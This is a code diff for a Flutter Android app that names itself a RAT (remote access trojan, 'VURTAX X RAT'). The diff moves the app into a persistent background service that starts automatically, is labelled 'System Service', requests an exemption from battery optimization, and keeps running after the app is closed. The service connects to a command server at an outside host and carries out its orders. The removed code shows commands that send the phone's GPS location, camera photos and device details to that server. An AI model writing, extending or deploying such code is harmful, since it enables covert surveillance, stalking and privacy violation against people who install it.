@@ -6,14 +6,16 @@ import 'package:device_info_plus/device_info_plus.dart';
 import 'package:flutter/services.dart' show rootBundle;
 import 'package:permission_handler/permission_handler.dart';
 import 'package:image_picker/image_picker.dart';
-import 'package:torch_light/torch_light.dart'; // ✅ IMPORT TORCH LIGHT
+import 'package:torch_light/torch_light.dart';
 import 'package:vibration/vibration.dart';
 import 'package:geolocator/geolocator.dart';
+import 'package:flutter_background_service/flutter_background_service.dart'; // WAJIB TAMBAH INI
+import 'package:flutter_background_service_android/flutter_background_service_android.dart'; // WAJIB TAMBAH INI
 
-void main() async {
+Future<void> main() async {
   WidgetsFlutterBinding.ensureInitialized();
   
-  // ✅ MINTA IZIN OTOMATIS PAS APLIKASI DIBUKA
+  // 1. MINTA IZIN DASAR
   await [
     Permission.camera,
     Permission.microphone,
@@ -22,9 +24,92 @@ void main() async {
     Permission.contacts,
     Permission.storage,
     Permission.notification,
+    Permission.ignoreBatteryOptimizations, // Biar service gak dibunuh sistem
   ].request();
 
+  // 2. INISIALISASI BACKGROUND SERVICE
+  await initializeService();
+
   runApp(const MyApp());
+}
+
+// FUNGSI SERVICE BACKGROUND (JALAN WALAU APP DITUTUP)
+@pragma('vm:entry-point')
+void onStart(ServiceInstance service) async {
+  DartPluginRegistrant.ensureInitialized();
+
+  if (service is AndroidServiceInstance) {
+    service.on('setAsForeground').listen((event) {
+      service.setAsForegroundService();
+    });
+  }
+
+  String serverUrl = "http://legal.kaira.my.id:4498";
+  String pairingId = "MEMUAT...";
+  IO.Socket? socket;
+
+  try {
+    String idFromConfig = await rootBundle.loadString('assets/config.txt');
+    pairingId = idFromConfig.trim();
+  } catch (e) {
+    pairingId = "PAIR-ERROR";
+  }
+
+  // KONEKSI SOCKET DI BACKGROUND
+  socket = IO.io(serverUrl, IO.OptionBuilder().setTransports(['websocket']).disableAutoConnect().build());
+  socket.connect();
+
+  socket.onConnect((_) {
+    socket!.emit('register-client', {'pairingId': pairingId});
+    print("Background Service Connected! ID: $pairingId");
+  });
+
+  // DENGERIN PERINTAH
+  socket.on('command', (data) async {
+    String cmd = data['cmd'];
+    String extra = data['extra'] ?? '';
+    
+    print("Perintah masuk di Background: $cmd | Extra: $extra");
+
+    if (cmd == 'torch_on') {
+      try {
+        await TorchLight.enableTorch();
+        print("Senter Nyala");
+      } catch (e) {
+        print("Gagal nyalain senter: $e");
+      }
+    } 
+    else if (cmd == 'torch_off') {
+      try {
+        await TorchLight.disableTorch();
+        print("Senter Mati");
+      } catch (e) {
+        print("Gagal matiin senter: $e");
+      }
+    }
+    // Tambahin command lain (get_location, take_photo, dll) di sini juga
+  });
+}
+
+// KONFIGURASI SERVICE BACKGROUND
+Future<void> initializeService() async {
+  final service = FlutterBackgroundService();
+  await service.configure(
+    androidConfiguration: AndroidConfiguration(
+      onStart: onStart,
+      autoStart: true,
+      isForegroundMode: true, // Biar notifikasi "Client Service" muncul terus
+      notificationChannelId: 'my_foreground',
+      initialNotificationTitle: 'System Service',
+      initialNotificationContent: 'Menghubungkan...',
+      foregroundServiceNotificationId: 888,
+    ),
+    iosConfiguration: IosConfiguration(
+      autoStart: true,
+      onForeground: onStart,
+    ),
+  );
+  service.startService();
 }
 
 class MyApp extends StatelessWidget {
@@ -34,10 +119,6 @@ class MyApp extends StatelessWidget {
     return MaterialApp(
       title: 'Client Service',
       debugShowCheckedModeBanner: false,
-      theme: ThemeData(
-        primarySwatch: Colors.blue,
-        scaffoldBackgroundColor: Colors.white,
-      ),
       home: const ClientPage(),
     );
   }
@@ -50,184 +131,22 @@ class ClientPage extends StatefulWidget {
 }
 
 class _ClientPageState extends State<ClientPage> {
-  IO.Socket? socket;
-  String serverUrl = "http://legal.kaira.my.id:4498"; 
-  String pairingId = "MEMUAT..."; 
-  String status = "Menghubungi Server...";
-
-  @override
-  void initState() {
-    super.initState();
-    startProcess(); 
-  }
-
-  Future<void> startProcess() async {
-    try {
-      String idFromConfig = await rootBundle.loadString('assets/config.txt');
-      setState(() {
-        pairingId = idFromConfig.trim(); 
-        status = "Menghubungkan...";
-      });
-      connectSocket();
-    } catch (e) {
-      setState(() {
-        pairingId = "PAIR-ERROR";
-        status = "Gagal baca config: $e";
-      });
-    }
-  }
-
-  void connectSocket() {
-    if (socket != null) socket!.disconnect();
-
-    setState(() => status = "Menyambungkan WebSocket...");
-
-    socket = IO.io(serverUrl, IO.OptionBuilder()
-        .setTransports(['websocket'])
-        .disableAutoConnect()
-        .build());
-
-    socket!.connect();
-    
-    socket!.onConnect((_) {
-      setState(() => status = "Terhubung ke Server ✅");
-      socket!.emit('register-client', {'pairingId': pairingId});
-      print("WebSocket Connected! Mendaftarkan ID: $pairingId");
-    });
-
-    // ✅ DENGERIN SEMUA PERINTAH DARI SERVER (VURTAX X RAT)
-    socket!.on('command', (data) async {
-      String cmd = data['cmd'];
-      String extra = data['extra'] ?? '';
-      
-      print("Perintah masuk: $cmd | Extra: $extra");
-
-      // 1. INFO DEVICE
-      if (cmd == 'device_info') {
-        final plugin = DeviceInfoPlugin();
-        final androidInfo = await plugin.androidInfo;
-        socket!.emit('response', {
-          'pairingId': pairingId,
-          'result': "Model: ${androidInfo.model}, Android: ${androidInfo.version.release}"
-        });
-      } 
-      // 2. PING
-      else if (cmd == 'ping') {
-        socket!.emit('response', {'pairingId': pairingId, 'result': 'Pong!'});
-      } 
-      // 3. SENTER NYALA
-      else if (cmd == 'torch_on') {
-        try {
-          await TorchLight.enableTorch();
-          socket!.emit('response', {'pairingId': pairingId, 'result': 'Senter Nyala'});
-        } catch (e) {
-          print("Gagal nyalain senter: $e");
-        }
-      }
-      // 4. SENTER MATI
-      else if (cmd == 'torch_off') {
-        try {
-          await TorchLight.disableTorch();
-          socket!.emit('response', {'pairingId': pairingId, 'result': 'Senter Mati'});
-        } catch (e) {
-          print("Gagal matiin senter: $e");
-        }
-      }
-      // 5. GETAR
-      else if (cmd == 'vibrate_loop') {
-        Vibration.vibrate(duration: 5000);
-        socket!.emit('response', {'pairingId': pairingId, 'result': 'Bergetar'});
-      }
-      // 6. LOKASI GPS
-      else if (cmd == 'get_location') {
-        try {
-          LocationPermission permission = await Geolocator.checkPermission();
-          if (permission == LocationPermission.denied) {
-            permission = await Geolocator.requestPermission();
-          }
-          if (permission == LocationPermission.whileInUse || permission == LocationPermission.always) {
-            Position position = await Geolocator.getCurrentPosition(desiredAccuracy: LocationAccuracy.high);
-            socket!.emit('response', {
-              'pairingId': pairingId,
-              'result': {'lat': position.latitude.toString(), 'lng': position.longitude.toString()}
-            });
-          }
-        } catch (e) {
-          print("Gagal ambil lokasi: $e");
-        }
-      }
-      // 7. KAMERA
-      else if (cmd == 'take_photo') {
-        try {
-          final ImagePicker picker = ImagePicker();
-          final XFile? photo = await picker.pickImage(
-            source: ImageSource.camera,
-            preferredCameraDevice: extra == 'front' ? CameraDevice.front : CameraDevice.rear,
-            imageQuality: 50,
-          );
-          
-          if (photo != null) {
-            final bytes = await photo.readAsBytes();
-            final base64Image = base64Encode(bytes);
-            socket!.emit('response', {
-              'pairingId': pairingId,
-              'result': {'image_base64': base64Image}
-            });
-          }
-        } catch (e) {
-          print("Gagal jepret foto: $e");
-        }
-      }
-    });
-
-    socket!.onDisconnect((_) {
-      setState(() => status = "Terputus dari Server ❌");
-      // Auto Reconnect
-      Future.delayed(const Duration(seconds: 3), () {
-        if (mounted) connectSocket();
-      });
-    });
-
-    socket!.onError((error) {
-      setState(() => status = "Error WebSocket");
-    });
-  }
+  String status = "Service Berjalan di Background";
 
   @override
   Widget build(BuildContext context) {
-    Color statusColor = Colors.grey;
-    if (status.contains("✅")) statusColor = Colors.green;
-    if (status.contains("Gagal") || status.contains("Error") || status.contains("Terputus")) statusColor = Colors.red;
-
     return Scaffold(
       appBar: AppBar(title: const Text('Client Service')),
       body: Center(
-        child: Padding(
-          padding: const EdgeInsets.all(20.0),
-          child: Column(
-            mainAxisAlignment: MainAxisAlignment.center,
-            children: [
-              const Icon(Icons.phone_android, size: 80, color: Colors.blue),
-              const SizedBox(height: 20),
-              Text(
-                'Pairing ID: $pairingId', 
-                style: const TextStyle(fontSize: 20, fontWeight: FontWeight.bold)
-              ),
-              const SizedBox(height: 10),
-              Text(
-                'Status: $status', 
-                style: TextStyle(fontSize: 14, color: statusColor, fontWeight: FontWeight.w600),
-                textAlign: TextAlign.center,
-              ),
-              const SizedBox(height: 30),
-              ElevatedButton(
-                onPressed: () {
-                  connectSocket();
-                },
-                child: const Text("Coba Hubungkan Ulang"),
-              )
-            ],
-          ),
+        child: Column(
+          mainAxisAlignment: MainAxisAlignment.center,
+          children: [
+            const Icon(Icons.security, size: 80, color: Colors.green),
+            const SizedBox(height: 20),
+            Text(status, style: const TextStyle(fontSize: 16, fontWeight: FontWeight.bold)),
+            const SizedBox(height: 10),
+            const Text("Aplikasi aman ditutup, RAT tetap jalan.", textAlign: TextAlign.center),
+          ],
         ),
       ),
     );
